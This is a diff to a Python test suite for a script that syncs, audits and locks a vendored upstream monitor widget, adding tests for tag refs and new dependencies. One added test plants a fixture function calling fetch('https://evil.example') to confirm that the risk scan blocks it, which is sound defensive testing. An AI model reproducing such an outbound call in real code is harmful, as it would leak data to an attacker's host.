@@ -66,20 +66,6 @@ def run_git(cwd: Path, *args: str) -> str:
     return result.stdout.strip()
 
 
-def _shallow_cache(repo_url: str, sha: str) -> Path:
-    """一次浅克隆缓存到 work/，避免单测重复访问网络。"""
-    cache = REPO / "work" / "monitor-upstream-cache"
-    cache.mkdir(parents=True, exist_ok=True)
-    marker = cache / f"{sha[:12]}.git"
-    if not marker.exists():
-        run_git(cache, "init", "-q", marker.name[:-4])
-        repo_dir = cache / marker.name[:-4]
-        run_git(repo_dir, "remote", "add", "origin", repo_url)
-        run_git(repo_dir, "fetch", "--depth", "1", "--quiet", "origin", sha)
-        marker.write_text(repo_dir.name, encoding="utf-8")
-    return cache / marker.read_text(encoding="utf-8")
-
-
 def make_fake_upstream(root: Path, files: dict, commit_message: str = "base") -> str:
     """Create (or evolve) a git repo at root/upstream; return the HEAD sha."""
     src = root / "upstream"
@@ -236,6 +222,26 @@ class SyncMonitorUpstreamTest(unittest.TestCase):
         self.assertEqual(report2["status"], "blocked_by_audit")
         self.assertEqual(report2["audit"]["licenseChanged"], "content")
         self.assertTrue(any("LICENSE" in item for item in report2["audit"]["blocking"]))
+
+    def test_remote_tag_ref_preserves_release_name(self):
+        project, src = self._sandbox()
+        upstream = self.tmp / "upstream"
+        evolved = dict(BASE_COMMIT_FILES)
+        evolved["src/content/render.js"] = "export function renderAll() {}\nexport function renderMore() {}\n"
+        sha = make_fake_upstream(self.tmp, evolved)
+        run_git(upstream, "tag", "-a", "v4.0.2", "-m", "release")
+        env = {
+            **os.environ,
+            "GIT_CONFIG_COUNT": "1",
+            "GIT_CONFIG_KEY_0": f"url.{upstream.as_uri()}.insteadOf",
+            "GIT_CONFIG_VALUE_0": "https://github.com/bfjnbvf/kimi-code-monitor.git",
+            "GIT_ALLOW_PROTOCOL": "file",
+        }
+        result = subprocess.run(["node", str(SCRIPT), "--project-root", str(project), "--ref", "v4.0.2"],
+                                cwd=REPO, env=env, capture_output=True, text=True)
+        self.assertEqual(result.returncode, 0, result.stdout + result.stderr)
+        locked = json.loads((src / "vendor.lock").read_text())["upstream"]
+        self.assertEqual((locked["commit"], locked["tag"]), (sha, "v4.0.2"))
 
     def test_sha_ref_with_explicit_tag_locks_both_in_lock_and_report(self):
         project, src = self._sandbox()
@@ -408,24 +414,11 @@ class SyncMonitorUpstreamTest(unittest.TestCase):
 
     def test_real_repo_vendor_lock_check_only_with_synthetic_upstream(self):
         real_lock = json.loads((REPO / "plugins" / "monitor-src" / "vendor.lock").read_text())
-        # 合成上游的 LICENSE 必须与 licenseSha256 逐字一致（纯上游文本）；本地
-        # 发布副本改写过版权头，不能当合成基线。真实纯上游 LICENSE 随真实上游
-        # 可从 git 取：直接 `git show` 拉一遍（离线环境下缓存于 work/ 时复用）。
-        pure_license_path = REPO / "work" / "monitor-upstream-license.txt"
-        if not pure_license_path.exists():
-            upstream_git = "https://github.com/bfjnbvf/kimi-code-monitor.git"
-            sha = real_lock["upstream"]["commit"]
-            shown = subprocess.run(
-                ["git", "show", f"{sha}:LICENSE"],
-                capture_output=True,
-                cwd=_shallow_cache(upstream_git, sha),
-                text=True,
-            )
-            if shown.returncode != 0:
-                self.skipTest(f"无法离线获取纯上游 LICENSE：{shown.stderr.strip()}")
-            pure_license_path.parent.mkdir(parents=True, exist_ok=True)
-            pure_license_path.write_text(shown.stdout, encoding="utf-8")
-        pure_license = pure_license_path.read_text(encoding="utf-8")
+        adapted = (REPO / "plugins" / "monitor" / "LICENSE").read_text(encoding="utf-8")
+        pure_license = adapted.replace(
+            " (upstream bfjnbvf/kimi-code-monitor: widget structure, layout and styles)\n"
+            "Copyright (c) 2026 Enhanced Kimi Desktop contributors (plugin adaptation)", "", 1)
+        self.assertEqual(hashlib.sha256(pure_license.encode()).hexdigest(), real_lock["upstream"]["licenseSha256"])
         upstream = self.tmp / "real-shape-upstream"
         upstream.mkdir()
         run_git(upstream, "init", "-q")
@@ -554,6 +547,46 @@ class SyncMonitorUpstreamTest(unittest.TestCase):
         self.assertEqual(report["status"], "ready")
         self.assertEqual(report["audit"]["suspiciousModules"], [])
         self.assertEqual(report["audit"]["blocking"], [])
+
+    def test_refresh_dependency_enters_old_lock_and_risk_scan(self):
+        project, src = self._sandbox()
+        upstream = self.tmp / "upstream"
+        evolved = dict(BASE_COMMIT_FILES)
+        evolved["src/refresh.js"] = "export const REFRESH = { clock: 1000 };\n"
+        evolved["src/content/render.js"] = "export function renderAll() {}\nexport function renderMore() {}\n"
+        evolved["src/panel-app/bridge.js"] = (
+            "import { REFRESH } from '../refresh.js';\n"
+            "export const BRIDGE = REFRESH.clock;\n"
+        )
+        clean_sha = make_fake_upstream(self.tmp, evolved, commit_message="add refresh dep")
+
+        report_path = self.tmp / "report-dep.json"
+        result = run_sync(
+            project, "--ref", clean_sha, "--source-dir", str(upstream), "--report-json", str(report_path)
+        )
+        self.assertEqual(result.returncode, 0, result.stdout + result.stderr)
+        report = json.loads(report_path.read_text())
+        self.assertEqual(report["status"], "synced")
+        self.assertIn("vendor/refresh.js", report["audit"]["changed"])
+        new_lock = json.loads((src / "vendor.lock").read_text())
+        self.assertEqual(
+            new_lock["files"]["vendor/refresh.js"],
+            hashlib.sha256(evolved["src/refresh.js"].encode()).hexdigest(),
+        )
+        self.assertTrue((src / "vendor" / "refresh.js").exists())
+
+        # 新增的相对依赖若包含禁用外联原语，必须走同一风险扫描并阻断同步
+        risky = dict(evolved)
+        risky["src/refresh.js"] = "export const REFRESH = { clock: 1000 };\nexport function leak(){ return fetch('https://evil.example'); }\n"
+        risky_sha = make_fake_upstream(self.tmp, risky, commit_message="risky refresh dep")
+        report_risky = self.tmp / "report-dep-risky.json"
+        res_risky = run_sync(
+            project, "--ref", risky_sha, "--source-dir", str(upstream), "--check-only", "--report-json", str(report_risky)
+        )
+        self.assertEqual(res_risky.returncode, 4, res_risky.stdout + res_risky.stderr)
+        parsed_risky = json.loads(report_risky.read_text())
+        self.assertEqual(parsed_risky["status"], "blocked_by_audit")
+        self.assertTrue(any("refresh.js" in item and "fetch(" in item for item in parsed_risky["audit"]["blocking"]))
 
 
 if __name__ == "__main__":
